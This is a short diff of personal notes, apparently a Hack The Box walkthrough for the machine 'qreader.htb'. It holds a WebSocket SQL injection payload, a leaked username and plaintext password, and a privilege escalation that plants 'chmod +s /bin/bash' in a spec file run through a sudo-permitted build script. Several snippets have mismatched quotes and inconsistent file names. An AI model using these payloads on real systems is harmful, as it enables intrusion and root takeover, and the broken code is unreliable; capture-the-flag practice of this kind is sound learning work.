@@ -1,0 +1,19 @@
+--> qreader.htb
+
+var ws = new WebSocket("ws://ws.qreader.htb:5789/version")
+ws.send(JSON.stringify({'version: '0.0.x\" UNION SELECT 1,2,3,4-- -\'}));
+
+$ python3 expl.py
+
+user: tkeller
+pass: denjanjade122566
+
+tkeller$ sudo -l
+--> build-installer.sh
+
+my.spec:
+import os
+os.system("chmod +s /bin/bash)
+
+tkeller$ sudo /usr/local/sbin/build-installer.sh build kev.spec
+tkeller$ bash -p
